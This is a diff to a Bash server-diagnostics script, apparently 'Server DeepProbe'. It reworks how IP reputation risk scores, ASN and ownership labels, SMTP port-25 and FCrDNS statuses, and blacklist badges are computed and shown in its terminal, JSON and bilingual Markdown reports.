+            l2_clean=$(printf '%s' "$l2_clean" | sed -E 's/[[:space:]]*\([A-Za-z0-9]+(-[A-Za-z0-9]+)+\)[[:space:]]*$//')
+            l2_clean=$(mask_inline_ips "$l2_clean")
+        fi
+        if ! is_bad_org_name "$l2_clean"; then
+            l2_org="$l2_clean"
             break
         fi
     done
-    if [[ $FULL_IP -eq 0 && -n "$l2_org" ]]; then
-        l2_org=$(printf '%s' "$l2_org" | sed -E 's/([0-9]{1,3}\.[0-9]{1,3})\.[0-9]{1,3}\.[0-9]{1,3}/\1.*.*/g')
-    fi
     [[ -z "$org" && "$lease_matched" != "true" && -n "$l2_org" ]] && org="$l2_org"
 
     local l2_meta="" eff_rir="${rdap_rir:-$rir}" auth_st="${rdap_type:-$w_status}" st_lbl=""
@@ -12815,7 +17614,7 @@ inspect_ip() {
                 [[ -n "$last_mpfx" ]] && hist_lines+=("  -> ${hop_txt}") || hist_lines+=("-> ${hop_txt}")
             fi
             plain_bgp_parts+=("${mpfx:+[$mpfx] }${hop_txt}")
-            ((hop_idx++))
+            ((++hop_idx))
         done
     fi
 
@@ -12826,6 +17625,12 @@ inspect_ip() {
         [[ -n "$hist_plain" ]] && hist_plain+=" | "
         hist_plain+="$joined_hops"
     fi
+
+    local s_ippure_n s_scam_n s_pxc_n s_airisk_n
+    s_ippure_n=$(norm_risk_score "$(kv_get "$dir/ippure" "score")")
+    s_scam_n=$(norm_risk_score "$(kv_get "$dir/scamalytics" "score")")
+    s_pxc_n=$(norm_risk_score "$(kv_get "$dir/proxycheck" "score")")
+    s_airisk_n=$(invert_env_to_risk_score "$(kv_get "$dir/ipforai" "env_score")")
 
     # ---------------- Build ANSI Report ----------------
     local report
@@ -12848,8 +17653,10 @@ inspect_ip() {
         if [[ -n "$asn" ]]; then
             printf "${Font_Cyan}%s${Font_Green}AS%s${Font_Suffix}\n" "${L[s1_asn]}" "$asn"
             [[ -n "$org" ]] && print_s1_wrapped "${L[s1_org]}" "$org" "$Font_Green"
-        else
+        elif ((asn_unassigned == 1)); then
             printf "${Font_Cyan}%s${Font_Yellow}%s${Font_Suffix}\n" "${L[s1_asn]}" "${L[s1_noasn]}"
+        else
+            printf "${Font_Cyan}%s${Font_Yellow}%s${Font_Suffix}\n" "${L[s1_asn]}" "${L[s1_unkasn]}"
         fi
         if [[ -n "$l2_base" || -n "$lease_tag_txt" ]]; then
             local l2_org_full="${l2_org}${l2_meta:+ ($l2_meta)}"
@@ -12932,13 +17739,17 @@ inspect_ip() {
         printf "${Font_Cyan}%s${Font_Suffix}" "${L[s1_attr]}"
         if [[ $is_native -eq 1 ]]; then
             printf "${Back_Green}${Font_White}${Font_B}%s${Font_Suffix} " "${L[s1_native]}"
-        else
+        elif [[ $is_native -eq 0 ]]; then
             printf "${Back_Red}${Font_White}${Font_B}%s${Font_Suffix} " "${L[s1_bcast]}"
+        else
+            printf "${Back_Yellow}${Font_White}${Font_B}%s${Font_Suffix} " "${L[s1_unver]}"
         fi
         case "$ownership_attr" in
             dual_isp)           printf "${Back_Green}${Font_White}${Font_B}%s${Font_Suffix}" "${L[s1_dual_isp]}" ;;
             isp)                printf "${Back_Green}${Font_White}${Font_B}%s${Font_Suffix}" "${L[s1_isp]}" ;;
             single_isp_hosting) printf "${Back_Yellow}${Font_White}${Font_B}%s${Font_Suffix}" "${L[s1_single_host]}" ;;
+            enterprise)         printf "${Back_Yellow}${Font_White}${Font_B}%s${Font_Suffix}" "${L[s1_ent]}" ;;
+            unknown)            printf "${Back_Yellow}${Font_White}${Font_B}%s${Font_Suffix}" "${L[s1_own_unk]}" ;;
             *)                  printf "${Back_Red}${Font_White}${Font_B}%s${Font_Suffix}" "${L[s1_hosting]}" ;;
         esac
         printf "\n"
@@ -12950,7 +17761,7 @@ inspect_ip() {
             "$(center_ascii "IPPure" 10)" \
             "$(center_ascii "IPForAI" 10)" \
             "$(center_ascii "ipregistry" 10)" \
-            "$(center_ascii "IP2Proxy" 10)" \
+            "$(center_ascii "IPQuery" 10)" \
             "$(center_ascii "IPinfo" 10)" \
             "$(center_ascii "ip-api" 10)"
         printf "${Font_Cyan}%s${Font_Suffix}%b%b%b%b%b%b\n" \
@@ -12958,63 +17769,61 @@ inspect_ip() {
             "$(type_badge "$u_ippure")" \
             "$(type_badge "$u_ipforai")" \
             "$(type_badge "$u_ipreg")" \
-            "$(type_badge "$u_px")" \
+            "$(type_badge "$c_ipq")" \
             "$(type_badge "$u_ipinfo")" \
             "$(type_badge "$u_ipapi")"
         printf "${Font_Cyan}%s${Font_Suffix}%b%b%b%b%b%b\n" \
             "${L[s2_com]}" \
-            "$(type_badge "$u_ippure")" \
+            "$(type_badge "")" \
             "$(type_badge "$c_ipforai")" \
             "$(type_badge "$c_ipreg")" \
-            "$(type_badge "$c_ipforai")" \
+            "$(type_badge "")" \
             "$(type_badge "$c_ipinfo")" \
-            "$(type_badge "$c_ipq")"
+            "$(type_badge "")"
 
         # Section 3: Risk Score
         print_section_header "${L[s3_title]}"
         printf "%b\n" "${L[s3_range]}"
 
-        local s_ippure s_scam s_env s_ipq
-        s_ippure=$(kv_get "$dir/ippure" "score")
-        if [[ "$s_ippure" =~ ^[0-9]+$ ]]; then
+        local s_int
+        if [[ -n "$s_ippure_n" ]]; then
+            s_int=$((10#${s_ippure_n%%.*}))
             local r_lbl="${L[r_low]}"
-            ((s_ippure < 10)) && r_lbl="${L[r_vlow]}"
-            ((s_ippure >= 25 && s_ippure < 55)) && r_lbl="${L[r_med]}"
-            ((s_ippure >= 55 && s_ippure < 80)) && r_lbl="${L[r_high]}"
-            ((s_ippure >= 80)) && r_lbl="${L[r_vhigh]}"
-            render_score_bar "IPPure" "$s_ippure" "$s_ippure" 25 55 100 8 "$r_lbl"
+            ((s_int < 10)) && r_lbl="${L[r_vlow]}"
+            ((s_int >= 25 && s_int < 55)) && r_lbl="${L[r_med]}"
+            ((s_int >= 55 && s_int < 80)) && r_lbl="${L[r_high]}"
+            ((s_int >= 80)) && r_lbl="${L[r_vhigh]}"
+            render_score_bar "IPPure" "$s_ippure_n" "$s_ippure_n" 25 55 100 8 "$r_lbl"
         fi
 
-        s_scam=$(kv_get "$dir/scamalytics" "score")
-        if [[ "$s_scam" =~ ^[0-9]+$ ]]; then
+        if [[ -n "$s_scam_n" ]]; then
+            s_int=$((10#${s_scam_n%%.*}))
             local r_lbl="${L[r_low]}"
-            ((s_scam < 10)) && r_lbl="${L[r_vlow]}"
-            ((s_scam >= 20 && s_scam < 60)) && r_lbl="${L[r_med]}"
-            ((s_scam >= 60 && s_scam < 90)) && r_lbl="${L[r_high]}"
-            ((s_scam >= 90)) && r_lbl="${L[r_vhigh]}"
-            render_score_bar "Scamalytics" "$s_scam" "$s_scam" 20 60 100 13 "$r_lbl"
+            ((s_int < 10)) && r_lbl="${L[r_vlow]}"
+            ((s_int >= 20 && s_int < 60)) && r_lbl="${L[r_med]}"
+            ((s_int >= 60 && s_int < 90)) && r_lbl="${L[r_high]}"
+            ((s_int >= 90)) && r_lbl="${L[r_vhigh]}"
+            render_score_bar "Scamalytics" "$s_scam_n" "$s_scam_n" 20 60 100 13 "$r_lbl"
         fi
 
-        s_env=$(kv_get "$dir/ipforai" "env_score")
-        if [[ "$s_env" =~ ^[0-9]+$ ]]; then
-            local s_risk=$((100 - s_env))
-            ((s_risk < 0)) && s_risk=0
+        if [[ -n "$s_pxc_n" ]]; then
+            s_int=$((10#${s_pxc_n%%.*}))
             local r_lbl="${L[r_low]}"
-            ((s_risk <= 10)) && r_lbl="${L[r_vlow]}"
-            ((s_risk >= 20 && s_risk <= 50)) && r_lbl="${L[r_med]}"
-            ((s_risk > 50 && s_risk < 80)) && r_lbl="${L[r_high]}"
-            ((s_risk >= 80)) && r_lbl="${L[r_vhigh]}"
-            render_score_bar "IPForAI" "$s_risk" "$s_risk" 20 55 100 9 "$r_lbl"
+            ((s_int < 10)) && r_lbl="${L[r_vlow]}"
+            ((s_int >= 33 && s_int < 66)) && r_lbl="${L[r_med]}"
+            ((s_int >= 66 && s_int < 85)) && r_lbl="${L[r_high]}"
+            ((s_int >= 85)) && r_lbl="${L[r_vhigh]}"
+            render_score_bar "ProxyCheck" "$s_pxc_n" "$s_pxc_n" 33 66 100 12 "$r_lbl"
         fi
 
-        s_ipq=$(kv_get "$dir/ipquery" "score")
-        if [[ "$s_ipq" =~ ^[0-9]+$ ]]; then
+        if [[ -n "$s_airisk_n" ]]; then
+            s_int=$((10#${s_airisk_n%%.*}))
             local r_lbl="${L[r_low]}"
-            ((s_ipq == 0)) && r_lbl="${L[r_vlow]}"
-            ((s_ipq >= 25 && s_ipq < 65)) && r_lbl="${L[r_med]}"
-            ((s_ipq >= 65 && s_ipq < 85)) && r_lbl="${L[r_high]}"
-            ((s_ipq >= 85)) && r_lbl="${L[r_vhigh]}"
-            render_score_bar "IPQuery" "$s_ipq" "$s_ipq" 25 65 100 9 "$r_lbl"
+            ((s_int <= 10)) && r_lbl="${L[r_vlow]}"
+            ((s_int >= 20 && s_int <= 50)) && r_lbl="${L[r_med]}"
+            ((s_int > 50 && s_int < 80)) && r_lbl="${L[r_high]}"
+            ((s_int >= 80)) && r_lbl="${L[r_vhigh]}"
+            render_score_bar "IPForAI" "$s_airisk_n" "$s_airisk_n" 20 55 100 9 "$r_lbl"
         fi
 
         # Section 4: Risk Factors (8-col label + 7 multi-factor DBs = 72 cols)
@@ -13177,8 +17986,11 @@ inspect_ip() {
                 if [[ "$mail_st" != "http_proxy" && "$mail_st" != "skip" ]]; then
                     case "$mail_st" in
                         "ok")         p25_txt="${L[s6_p25_ok]}" ;;
+                        "banner")     p25_txt="${L[s6_p25_banner]}" ;;
                         "reject")     p25_txt="${L[s6_p25_rej]}" ;;
                         "proxy_deny") p25_txt="${L[s6_p25_px_no]}"; listen_note="" ;;
+                        "noipv6")     p25_txt="${L[s6_p25_no6]}"; listen_note="" ;;
+                        "dnserr")     p25_txt="${L[s6_p25_dnserr]}"; listen_note="" ;;
                         *)            p25_txt="${L[s6_p25_no]}" ;;
                     esac
                     if [[ -n "$listen_note" ]] && (($(display_width "$p25_txt") + $(display_width "$listen_note") > s6_max_w)); then
@@ -13193,7 +18005,7 @@ inspect_ip() {
                         name="${entry%%:*}"
                         st=""
                         [[ -f "$dir/smtp_$name" ]] && st=$(cat "$dir/smtp_$name")
-                        [[ "$st" == "ok" || "$st" == "reject" ]] && any_mx_conn=1
+                        [[ "$st" == "ok" || "$st" == "reject" || "$st" == "banner" ]] && any_mx_conn=1
                     done
                     if [[ $any_mx_conn -eq 1 ]]; then
                         printf "${Font_Cyan}%s${Font_Suffix}" "${L[s6_conn]}"
@@ -13204,9 +18016,10 @@ inspect_ip() {
                             [[ -f "$dir/smtp_$name" ]] && st=$(cat "$dir/smtp_$name")
                             mx_bw=$((${#name} + 1))
                             case "$st" in
-                                ok)     mx_badge="+${Back_Green}${Font_White}${Font_B}${name}${Font_Suffix}" ;;
-                                reject) mx_badge="!${Back_Yellow}${Font_White}${Font_B}${name}${Font_Suffix}" ;;
-                                *)      mx_badge="-${Back_Red}${Font_White}${Font_B}${name}${Font_Suffix}" ;;
+                                ok)            mx_badge="+${Back_Green}${Font_White}${Font_B}${name}${Font_Suffix}" ;;
+                                reject|banner) mx_badge="!${Back_Yellow}${Font_White}${Font_B}${name}${Font_Suffix}" ;;
+                                noipv6|dnserr) mx_badge="~${Font_D}${name}${Font_Suffix}" ;;
+                                *)             mx_badge="-${Back_Red}${Font_White}${Font_B}${name}${Font_Suffix}" ;;
                             esac
                             if ((mx_cur_w > 0 && mx_cur_w + 1 + mx_bw > s6_max_w)); then
                                 printf "\n%*s" "$s6_pad_w" ""
@@ -13219,7 +18032,7 @@ inspect_ip() {
                             ((mx_cur_w += mx_bw))
                         done
                         printf "\n"
-                    else
+                    elif [[ "$mail_st" != "noipv6" && "$mail_st" != "dnserr" ]]; then
                         printf "${Font_Cyan}%s%b${Font_Suffix}\n" "${L[s6_conn]}" "${L[s6_unreach]}"
                     fi
                 fi
@@ -13235,6 +18048,7 @@ inspect_ip() {
                             dyn)          printf "${Font_Yellow}Generic/Dynamic PTR (FCrDNS OK, spam risk)${Font_Suffix}\n" ;;
                             mismatch_dyn) printf "${Font_Yellow}Generic PTR & Forward Mismatch${Font_Suffix}\n" ;;
                             mismatch)     printf "${Font_Yellow}Unverified (PTR exists, forward A/AAAA mismatch)${Font_Suffix}\n" ;;
+                            unknown)      printf "${Font_Yellow}Unverified (DNS Lookup Timeout/Unavailable)${Font_Suffix}\n" ;;
                             *)            printf "${Font_Red}Missing PTR (Direct Port 25 mail likely rejected)${Font_Suffix}\n" ;;
                         esac
                     else
@@ -13243,6 +18057,7 @@ inspect_ip() {
                             dyn)          printf "${Font_Yellow}受限（正反向闭环，但属动态/泛解析特征）${Font_Suffix}\n" ;;
                             mismatch_dyn) printf "${Font_Yellow}未闭环（泛解析特征且正向未指回本 IP）${Font_Suffix}\n" ;;
                             mismatch)     printf "${Font_Yellow}未闭环（存在 PTR 记录，但正向未指回本 IP）${Font_Suffix}\n" ;;
+                            unknown)      printf "${Font_Yellow}待验（反向或正向 DNS 查询不可用）${Font_Suffix}\n" ;;
                             *)            printf "${Font_Red}缺失（无 PTR 记录，Gmail/Outlook 直投易拒收）${Font_Suffix}\n" ;;
                         esac
                     fi
@@ -13271,21 +18086,25 @@ inspect_ip() {
                         esac
                     fi
                     if [[ -f "$dir/web_blocklistde" ]]; then
-                        local b_r
-                        IFS='|' read -r _ b_r <"$dir/web_blocklistde"
-                        if [[ "${b_r:-0}" == "0" ]]; then
+                        local b_a b_r
+                        IFS='|' read -r b_a b_r <"$dir/web_blocklistde"
+                        if [[ "${b_a:-0}" == "0" && "${b_r:-0}" == "0" ]]; then
                             add_web_badge "$Back_Green" "Blocklist.de:0"
-                        else
+                        elif [[ "${b_r:-0}" != "0" ]]; then
                             add_web_badge "$Back_Red" "Blocklist.de:${b_r}"
+                        else
+                            add_web_badge "$Back_Red" "Blocklist.de:${b_a}"
                         fi
                     fi
                     if [[ -f "$dir/web_sfs" ]]; then
-                        local s_ap s_fr
+                        local s_ap s_fr s_hit
                         IFS='|' read -r s_ap s_fr <"$dir/web_sfs"
                         if [[ "${s_ap:-0}" == "0" ]]; then
                             add_web_badge "$Back_Green" "StopForumSpam:0"
                         else
-                            add_web_badge "$Back_Red" "StopForumSpam:${s_fr}"
+                            s_hit="$s_fr"
+                            [[ -z "$s_hit" || "$s_hit" == "0" ]] && s_hit="$s_ap"
+                            add_web_badge "$Back_Red" "StopForumSpam:${s_hit}"
                         fi
                     fi
                     if [[ -f "$dir/web_mxtoolbox" ]]; then
@@ -13349,12 +18168,12 @@ inspect_ip() {
                     local bf bst bname
                     for bf in "$dir"/bl_*; do
                         [[ -f "$bf" ]] || continue
-                        ((bl_t++))
+                        ((++bl_t))
                         IFS='|' read -r bst bname <"$bf"
                         case "$bst" in
-                            clean)  ((bl_c++)) ;;
-                            marked) ((bl_m++)) ;;
-                            listed) ((bl_b++)); bl_hits+=("$bname") ;;
+                            clean)  ((++bl_c)) ;;
+                            marked) ((++bl_m)) ;;
+                            listed) ((++bl_b)); bl_hits+=("$bname") ;;
                         esac
                     done
                     if ((bl_t > 0)); then
@@ -13380,6 +18199,8 @@ inspect_ip() {
                             done
                             printf "${Font_Suffix}\n"
                         fi
+                    else
+                        printf "${Font_Cyan}%s%b\n" "${L[s6_dnsbl]}" "${L[s6_bl_err]}"
                     fi
                 fi
             )
@@ -13448,9 +18269,9 @@ inspect_ip() {
         local bl_t=0 bl_c=0 bl_m=0 bl_b=0 bf bst
         for bf in "$dir"/bl_*; do
             [[ -f "$bf" ]] || continue
-            ((bl_t++))
+            ((++bl_t))
             IFS='|' read -r bst _ <"$bf"
-            case "$bst" in clean) ((bl_c++)) ;; marked) ((bl_m++)) ;; listed) ((bl_b++)) ;; esac
+            case "$bst" in clean) ((++bl_c)) ;; marked) ((++bl_m)) ;; listed) ((++bl_b)) ;; esac
         done
 
         jq -cn \
@@ -13467,19 +18288,20 @@ inspect_ip() {
             --arg prefix_history "$hist_plain" \
             --arg city "$city_str" \
             --arg cc "$cc" \
-            --arg reg_cc "$reg_cc" \
+            --arg reg_cc "$eff_reg_cc" \
+            --arg rir_reg_cc "$reg_cc" \
             --arg tz "$tz" \
             --arg ggeo "$gem_loc" \
             --arg gcc "$gem_cc" \
             --arg mcc "$meta_cc" \
             --arg mcountry "$meta_name" \
-            --argjson native "$([[ $is_native -eq 1 ]] && echo true || echo false)" \
+            --argjson native "$(if [[ $is_native -eq 1 ]]; then echo true; elif [[ $is_native -eq 0 ]]; then echo false; else echo null; fi)" \
             --arg ownership "$ownership_attr" \
             --argjson skip_mail "$SKIP_MAIL" \
-            --arg s_ippure "$(kv_get "$dir/ippure" "score")" \
-            --arg s_scam "$(kv_get "$dir/scamalytics" "score")" \
-            --arg s_ipforai_env "$(kv_get "$dir/ipforai" "env_score")" \
-            --arg s_ipquery "$(kv_get "$dir/ipquery" "score")" \
+            --arg s_ippure "$s_ippure_n" \
+            --arg s_scam "$s_scam_n" \
+            --arg s_proxycheck "$s_pxc_n" \
+            --arg s_ipforai_risk "$s_airisk_n" \
             --arg reg_suite "$suite" \
             --arg mail_p25 "$([[ -f "$dir/mail_local" ]] && cat "$dir/mail_local" || echo "")" \
             --arg mail_fcrdns "$([[ -f "$dir/mail_fcrdns" ]] && cut -d'|' -f1 <"$dir/mail_fcrdns" || echo "")" \
@@ -13493,7 +18315,7 @@ inspect_ip() {
             --argjson bl_listed "$bl_b" \
             '{
                 head: ({ version: $ver } + (if $project_url=="" then {} else { projectUrl: $project_url } end) + { time: $time, ip: $ip, stack: $stack, imageUrl: (if $img_url=="" then null else $img_url end) }),
-                basic: {
+                basic: ({
                     asn: (if $asn=="" then null else ("AS"+$asn) end),
                     organization: (if $org=="" then null else $org end),
                     prefixAssignment: (if $prefix_assign=="" then null else $prefix_assign end),
@@ -13501,18 +18323,19 @@ inspect_ip() {
                     prefixHistory: (if $prefix_history=="" then null else $prefix_history end),
                     city: (if $city=="" then null else $city end),
                     countryCode: (if $cc=="" then null else $cc end),
-                    registeredCountryCode: (if $reg_cc=="" then null else $reg_cc end),
+                    registeredCountryCode: (if $reg_cc=="" then null else $reg_cc end)
+                } + (if ($rir_reg_cc != "" and $rir_reg_cc != $reg_cc) then { parentRegisteredCountryCode: $rir_reg_cc } else {} end) + {
                     timezone: (if $tz=="" then null else $tz end),
                     googleGeo: (if $ggeo=="" then null else { location: $ggeo, countryCode: $gcc } end),
                     metaGeo: (if $mcc=="" then null else { countryCode: $mcc, country: $mcountry } end),
                     isNative: $native,
-                    ownership: (if $ownership=="" then null else $ownership end)
-                },
+                    ownership: (if ($ownership=="" or $ownership=="unknown") then null else $ownership end)
+                }),
                 scores: {
-                    ippureFraudScore: (if $s_ippure=="" then null else ($s_ippure|tonumber) end),
-                    scamalyticsScore: (if $s_scam=="" then null else ($s_scam|tonumber) end),
-                    ipforaiRiskScore: (if $s_ipforai_env=="" then null else ([0, (100 - ($s_ipforai_env|tonumber))] | max) end),
-                    ipqueryRiskScore: (if $s_ipquery=="" then null else ($s_ipquery|tonumber) end)
+                    ippureFraudScore: ($s_ippure | tonumber? // null),
+                    scamalyticsScore: ($s_scam | tonumber? // null),
+                    proxycheckRiskScore: ($s_proxycheck | tonumber? // null),
+                    ipforaiRiskScore: ($s_ipforai_risk | tonumber? // null)
                 },
                 unlock: {
                     global: $global_media,
@@ -13534,9 +18357,7 @@ inspect_ip() {
             }'
     )
     if [[ $MODE_OUTPUT -eq 1 && "$OUTPUT_FILE" =~ \.[sS][vV][gG]$ ]]; then
-        local svg_ext="${OUTPUT_FILE##*.}"
-        local svg_base="${OUTPUT_FILE%.*}"
-        render_report_svg "Server DeepProbe · IPv${stack} · ${ip_disp}" "${svg_base}_ip_v${stack}.${svg_ext}" <<<"$report_body"
+        render_report_svg "Server DeepProbe · IPv${stack} · ${ip_disp}" "$(svg_output_target_path "ip_v${stack}")" 1 <<<"$report_body" || exit $?
     fi
 
     if ((quiet_buf == 0)); then
@@ -13562,8 +18383,10 @@ inspect_ip() {
                 web)     tag="⚠️ WebOnly" ;;
                 app)     tag="⚠️ AppOnly" ;;
                 idc)     tag="⚠️ IDC" ;;
+                limited) tag="⚠️ Limited" ;;
                 captcha) tag="⚠️ CAPTCHA" ;;
                 ro_edit) tag="⚠️ EditBlocked" ;;
+                pending) tag="⏳ Pending" ;;
                 noipv6)  tag="➖ NoIPv6" ;;
                 *)       tag="❌ Failed" ;;
             esac
@@ -13578,8 +18401,10 @@ inspect_ip() {
                 web)     tag="⚠️ 仅网页" ;;
                 app)     tag="⚠️ 仅APP" ;;
                 idc)     tag="⚠️ 机房受限" ;;
+                limited) tag="⚠️ 受约束" ;;
                 captcha) tag="⚠️ 需验证" ;;
                 ro_edit) tag="⚠️ 禁编辑" ;;
+                pending) tag="⏳ 待支持" ;;
                 noipv6)  tag="➖ 无IPv6" ;;
                 *)       tag="❌ 失败" ;;
             esac
@@ -13593,49 +18418,69 @@ inspect_ip() {
     ip_md=$(
         local cn=1
         [[ "$LANG_CODE" == "en" ]] && cn=0
-        local nat_md own_md
+        local nat_md own_md reg_md org_md="${org//|//}" l2_md="${l2_plain//|//}" lease_md="${lease_name//|//}"
+        local asn_md
+        if [[ -n "$asn" ]]; then
+            asn_md="AS${asn}"
+        elif ((asn_unassigned == 1)); then
+            asn_md="${L[s1_noasn]}"
+        else
+            asn_md="${L[s1_unkasn]}"
+        fi
         if ((cn)); then
-            [[ $is_native -eq 1 ]] && nat_md="原生 IP" || nat_md="广播 IP"
+            if [[ $is_native -eq 1 ]]; then nat_md="原生 IP"; elif [[ $is_native -eq 0 ]]; then nat_md="广播 IP"; else nat_md="归属待验"; fi
             case "$ownership_attr" in
                 dual_isp)           own_md="双 ISP 家宽" ;;
                 isp)                own_md="家宽 ISP" ;;
                 single_isp_hosting) own_md="单 ISP 托管" ;;
+                enterprise)         own_md="政企 / 教育网" ;;
+                unknown)            own_md="类型未知" ;;
                 *)                  own_md="机房 / 云托管" ;;
             esac
+            reg_md="\`[${eff_reg_cc:--}]\`"
+            if [[ -n "$rir_cc" && -n "$sub_reg_cc" && "$rir_cc" != "$sub_reg_cc" ]]; then
+                reg_md="\`[${sub_reg_cc}]\` (父网 \`[${rir_cc}]\`)"
+            fi
             printf "### IPv%s 质量与流媒体/AI 解锁（\`%s\`）\n\n" "$stack" "$ip_disp"
             [[ -n "$img_url" ]] && printf "![IPv%s 质量与解锁报告](%s)\n\n" "$stack" "$img_url"
             printf "| 基础与风控维度 | 检测结果 |\n| :--- | :--- |\n"
-            printf "| **ASN / 组织** | \`%s\` · %s |\n" "${asn:+AS$asn}" "${org:-未知}"
-            [[ -n "$l2_plain" ]] && printf "| **网段归属** | \`%s\`%s |\n" "$l2_plain" "${lease_name:+ · 租赁平台: \`$lease_name\`}"
-            printf "| **地区与属性** | 注册地 \`[%s]\` / 使用地 \`[%s] %s\` · **%s · %s** |\n" "${reg_cc:--}" "${cc:--}" "${country_name:-}" "$nat_md" "$own_md"
+            printf "| **ASN / 组织** | \`%s\` · %s |\n" "$asn_md" "${org_md:-未知}"
+            [[ -n "$l2_md" ]] && printf "| **网段归属** | \`%s\`%s |\n" "$l2_md" "${lease_md:+ · 租赁平台: \`$lease_md\`}"
+            printf "| **地区与属性** | 注册地 %s / 使用地 \`[%s] %s\` · **%s · %s** |\n" "$reg_md" "${cc:--}" "${country_name:-}" "$nat_md" "$own_md"
             if [[ -n "$gem_loc" || -n "$meta_cc" ]]; then
                 printf "| **Google / Meta 定位** | Google: \`[%s] %s\` · Meta: \`[%s] %s\` |\n" "${gem_cc:-?}" "${gem_loc:--}" "${meta_cc:-?}" "${meta_name:--}"
             fi
         else
-            [[ $is_native -eq 1 ]] && nat_md="Native IP" || nat_md="Broadcast IP"
-            own_md="$ownership_attr"
+            if [[ $is_native -eq 1 ]]; then nat_md="Native IP"; elif [[ $is_native -eq 0 ]]; then nat_md="Broadcast IP"; else nat_md="Unverified"; fi
+            case "$ownership_attr" in
+                dual_isp)           own_md="Dual-ISP Residential" ;;
+                isp)                own_md="Residential ISP" ;;
+                single_isp_hosting) own_md="Single-ISP Hosting" ;;
+                enterprise)         own_md="Enterprise / Edu" ;;
+                unknown)            own_md="Unknown Type" ;;
+                *)                  own_md="Datacenter / Cloud" ;;
+            esac
+            reg_md="\`[${eff_reg_cc:--}]\`"
+            if [[ -n "$rir_cc" && -n "$sub_reg_cc" && "$rir_cc" != "$sub_reg_cc" ]]; then
+                reg_md="\`[${sub_reg_cc}]\` (Parent \`[${rir_cc}]\`)"
+            fi
             printf "### IPv%s Quality & Unlock Report (\`%s\`)\n\n" "$stack" "$ip_disp"
             [[ -n "$img_url" ]] && printf "![IPv%s Quality Report](%s)\n\n" "$stack" "$img_url"
             printf "| Attribute | Value |\n| :--- | :--- |\n"
-            printf "| **ASN / Org** | \`%s\` · %s |\n" "${asn:+AS$asn}" "${org:-Unknown}"
-            printf "| **Geo & Type** | Reg \`[%s]\` / Geo \`[%s] %s\` · **%s · %s** |\n" "${reg_cc:--}" "${cc:--}" "${country_name:-}" "$nat_md" "$own_md"
+            printf "| **ASN / Org** | \`%s\` · %s |\n" "$asn_md" "${org_md:-Unknown}"
+            [[ -n "$l2_md" ]] && printf "| **Prefix / Subnet** | \`%s\`%s |\n" "$l2_md" "${lease_md:+ · Lease: \`$lease_md\`}"
+            printf "| **Geo & Type** | Reg %s / Geo \`[%s] %s\` · **%s · %s** |\n" "$reg_md" "${cc:--}" "${country_name:-}" "$nat_md" "$own_md"
+            if [[ -n "$gem_loc" || -n "$meta_cc" ]]; then
+                printf "| **Google / Meta Geo** | Google: \`[%s] %s\` · Meta: \`[%s] %s\` |\n" "${gem_cc:-?}" "${gem_loc:--}" "${meta_cc:-?}" "${meta_name:--}"
+            fi
         fi
 
-        local s_ip1 s_sc1 s_env1 s_iq1 s_ai_r=""
-        s_ip1=$(kv_get "$dir/ippure" "score")
-        s_sc1=$(kv_get "$dir/scamalytics" "score")
-        s_env1=$(kv_get "$dir/ipforai" "env_score")
-        s_iq1=$(kv_get "$dir/ipquery" "score")
-        if [[ "$s_env1" =~ ^[0-9]+$ ]]; then
-            s_ai_r=$((100 - s_env1))
-            ((s_ai_r < 0)) && s_ai_r=0
-        fi
         if ((cn)); then
-            printf "| **多源风险评分** | IPPure: \`%s\` · Scamalytics: \`%s\` · IPForAI: \`%s\` · IPQuery: \`%s\` |\n" \
-                "${s_ip1:-N/A}" "${s_sc1:-N/A}" "${s_ai_r:-N/A}" "${s_iq1:-N/A}"
+            printf "| **多源风险评分** | IPPure: \`%s\` · Scamalytics: \`%s\` · ProxyCheck: \`%s\` · IPForAI: \`%s\` |\n" \
+                "${s_ippure_n:-N/A}" "${s_scam_n:-N/A}" "${s_pxc_n:-N/A}" "${s_airisk_n:-N/A}"
         else
-            printf "| **Risk Scores** | IPPure: \`%s\` · Scamalytics: \`%s\` · IPForAI: \`%s\` · IPQuery: \`%s\` |\n" \
-                "${s_ip1:-N/A}" "${s_sc1:-N/A}" "${s_ai_r:-N/A}" "${s_iq1:-N/A}"
+            printf "| **Risk Scores** | IPPure: \`%s\` · Scamalytics: \`%s\` · ProxyCheck: \`%s\` · IPForAI: \`%s\` |\n" \
+                "${s_ippure_n:-N/A}" "${s_scam_n:-N/A}" "${s_pxc_n:-N/A}" "${s_airisk_n:-N/A}"
         fi
 
         if [[ $SKIP_MAIL -eq 0 ]]; then
@@ -13644,9 +18489,9 @@ inspect_ip() {
             [[ -f "$dir/mail_fcrdns" ]] && mfcr=$(cut -d'|' -f1 <"$dir/mail_fcrdns")
             for bf in "$dir"/bl_*; do
                 [[ -f "$bf" ]] || continue
-                ((bl_t++))
+                ((++bl_t))
                 IFS='|' read -r bst _ <"$bf"
-                [[ "$bst" == "listed" ]] && ((bl_b++))
+                [[ "$bst" == "listed" ]] && ((++bl_b))
             done
             if ((cn)); then
                 printf "| **邮局与黑名单** | 25端口: \`%s\` · FCrDNS: \`%s\`%s |\n" \
@@ -13735,10 +18580,10 @@ inspect_ip() {
 }
 
 run_module_ip() {
-    local ip_live_av=0
+    local ip_live_av=-1
     IFS='|' read -r _ ip_live_av _ _ <<<"$(read_live_mem_kb)"
     # Run IPv4 and IPv6 concurrently when >= 384 MiB RAM is free; fall back to sequential on ultra-low-RAM (<384 MiB) boxes
-    if [[ $HAS_V4 -eq 1 && $CHECK_V4 -eq 1 && $HAS_V6 -eq 1 && $CHECK_V6 -eq 1 ]] && ((ip_live_av == 0 || ip_live_av >= 393216)); then
+    if [[ $HAS_V4 -eq 1 && $CHECK_V4 -eq 1 && $HAS_V6 -eq 1 && $CHECK_V6 -eq 1 ]] && ((ip_live_av < 0 || ip_live_av >= 393216)); then
         local tag_lbl="IPv4 + IPv6"
         [[ "$LANG_CODE" == "cn" ]] && tag_lbl="双栈 IP 质量"
         start_spinner "$tag_lbl" "${L[prog_db]}" 45
@@ -13787,7 +18632,7 @@ run_module_ip() {
 #           NextTrace 9-Route Return Path Analysis & Global Throughput Benchmark
 # ==============================================================================
 
-NET_MOD_VERSION="v2026.12.25"
+NET_MOD_VERSION="v2026.12.28"
 
 # Format Mbps nicely (e.g. 845 Mbps, 9.42 Gbps, or -)
 fmt_mbps() {
@@ -13934,6 +18779,15 @@ order_hub_endpoints_by_rtt() {
 # Output: avg_ms|loss_pct
 probe_tcp_latency_stack() {
     local stack="$1" host="$2" tcp_port="${3:-80}" count="${4:-10}"
+    if [[ -n "$USE_NIC" && -z "$RAW_PROXY" ]]; then
+        local b_st="" b_ip=""
